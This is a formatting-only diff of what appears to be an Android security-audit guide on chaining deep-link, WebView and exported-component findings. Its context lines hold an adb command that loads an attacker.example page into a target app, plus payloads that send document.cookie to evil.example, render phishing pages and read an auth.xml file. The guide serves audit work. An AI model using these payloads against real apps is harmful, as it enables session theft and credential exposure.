@@ -20,7 +20,7 @@ anything else.
 ### CHAIN-01 · deep link → WebView → native bridge
 
 | Step | What to look for |
-|---|---|
+| --- | --- |
 | Entry | An intent-filter or exported Activity taking a `url`, `path`, `page`, `link`, `redirect`, `next` or `html` parameter |
 | Delivery | The handler passing that value to `loadUrl` / `loadData`, or into a router class that ends at a WebView |
 | Target | That WebView having `addJavascriptInterface`, or `setAllowUniversalAccessFromFileURLs(true)` |
@@ -38,7 +38,7 @@ and data. No malware installed; one link.
 4. Check the validation between them. A `contains("trusted.com")` check is not
    validation: `trusted.com.evil.com` passes it.
 
-```
+```bash
 adb shell am start -a android.intent.action.VIEW \
   -d 'myapp://open?url=https://attacker.example/bridge.html' com.target.app
 ```
@@ -49,7 +49,7 @@ Same entry, different target: the WebView holds session state - cookies, an
 injected `Authorization` header - and loads whatever URL it is handed.
 
 | Payload | Result |
-|---|---|
+| --- | --- |
 | `myapp://open?url=https://evil.example/phish` | Attacker page renders inside the app's trusted UI, with the session cookie jar |
 | `myapp://open?url=javascript:fetch('https://evil.example/?c='+document.cookie)` | Script runs in the WebView's context - cookies, DOM, bridges |
 | `myapp://open?url=file:///data/data/com.target/shared_prefs/auth.xml` | Local file read where file access is permitted |
@@ -63,7 +63,7 @@ schemes. Check for that specifically.
 ## The rest of the table
 
 | Chain | Entry | Target | Why it matters |
-|---|---|---|---|
+| --- | --- | --- | --- |
 | CHAIN-03 | Exported provider (PLATFORM-01) | SQL by concatenation (CODE-01) | Any app reads the whole database |
 | CHAIN-04 | Exported component (PLATFORM-01) | Unvalidated Intent data (PLATFORM-02/03) | A malicious app drives privileged behaviour |
 | CHAIN-05 | Backup enabled (STORAGE-04) | Credential in storage (SECRET-01/STORAGE-03) | Session stolen over USB, no root |
@@ -85,8 +85,8 @@ Two findings do not chain merely because both exist. Before reporting one:
   app, the chain has no start.
 - **Actually worse.** If the combination is no worse than the stronger half,
   report the stronger half and stop.
-- **Not double-counting.** One issue described from two files is one finding, not
-  a chain.
+- **Not double-counting.** One issue described from two files is one finding,
+  not a chain.
 
 A chain you cannot describe step by step is a chain you have not found yet. Say
 what you would need to read to settle it, and report the halves.
